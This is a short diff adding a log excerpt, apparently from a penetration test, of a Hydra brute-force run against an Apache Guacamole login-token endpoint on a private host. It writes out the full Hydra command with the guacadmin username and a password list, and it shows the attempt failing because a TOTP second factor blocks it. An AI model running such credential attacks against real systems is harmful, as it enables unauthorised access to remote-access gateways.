@@ -1,0 +1,8 @@
+[S10] hydra against the Guacamole token endpoint...
+  probe:403
+  [DATA] max 2 tasks per 1 server, overall 2 tasks, 5 login tries (l:1/p:5), ~3 tries per task
+  [DATA] attacking http-post-form://10.10.2.20:8080/guacamole/api/tokens:username=^USER^&password=^PASS^:F=403
+  1 of 1 target completed, 0 valid password found
+  Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-08 14:30:51
+  # Hydra v9.4 run at 2026-12-08 14:30:49 on 10.10.2.20 http-post-form (hydra -l guacadmin -P /tmp/gpw.txt -t2 -f -o /tmp/g.out -s 8080 10.10.2.20 http-post-form /guacamole/api/tokens:username=^USER^&password=^PASS^:F=403)
+[S10] BLOCKED: no valid web token — TOTP second factor blocks the brute force
